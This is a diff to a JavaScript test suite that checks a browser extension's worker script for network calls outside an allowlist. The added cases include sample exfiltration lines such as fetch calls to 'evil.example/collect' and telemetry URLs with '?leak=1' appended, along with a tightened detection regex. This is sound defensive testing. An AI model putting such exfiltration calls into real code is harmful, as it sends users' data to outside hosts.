@@ -12,9 +12,7 @@ const candidatePackageVersion = '1.1.1-beta.5';
 const candidateChromeVersion = '1.1.1';
 const candidateArchive = `ClearChoice-v${candidatePackageVersion}-unpacked.zip`;
 const allowedWorkerUrls = new Set([
-  'https://clearchoice-beta-service.daksh07.workers.dev',
   'https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry',
-  'https://clearchoice-beta-service.daksh07.workers.dev/feedback',
   'https://help.netflix.com/en/node/407',
   'https://support.spotify.com/us/article/cancel-premium/',
   'https://netflix.com',
@@ -313,6 +311,12 @@ test.each([
   ['mixed allowlisted and unallowlisted URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry"); fetch("https://evil.example/collect");'],
   ['unallowlisted URL without fetch', 'const endpoint = "https://evil.example/collect";'],
   ['query string appended to telemetry URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry?leak=1");'],
+  ['closing paren before query leak in telemetry URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry)?leak=1");'],
+  ['backslash escape inside telemetry URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry\\x2fextra");'],
+  ['bare service origin concatenated with another path', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev" + "/other");'],
+  ['telemetry URL concatenated with extra path', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry" + "/extra");'],
+  ['co-present telemetry URL with fetch to allowlisted non-telemetry URL', 'const ok = "https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry"; fetch("https://netflix.com");'],
+  ['protocol-relative URL passed to fetch', 'const ok = "https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry"; fetch("//evil.example/collect");'],
   ['fetch with non-telemetry allowlisted URL', 'fetch("https://netflix.com");'],
   ['XMLHttpRequest in worker.js', 'new XMLHttpRequest();'],
   ['WebSocket in worker.js', 'new WebSocket("wss://clearchoice-beta-service.daksh07.workers.dev");'],
@@ -347,7 +351,8 @@ test('built dist manifest and runtime assets satisfy package validation', () => 
   for (const [assetPath, source] of runtimeAssetEntries(dist)) {
     if (assetPath === distWorkerPath) {
       expect(source).not.toMatch(/\b(?:XMLHttpRequest|WebSocket)\b/);
-      for (const url of source.match(/https?:\/\/[^\s"'`<>\\)]+/gi) ?? []) {
+      expect(source).not.toMatch(/["'`]\/\/[a-z0-9]/i);
+      for (const url of source.match(/https?:\/\/[^\s"'`<>]+/gi) ?? []) {
         expect(allowedWorkerUrls.has(url), `unexpected URL in dist/worker.js: ${url}`).toBe(true);
       }
     } else {
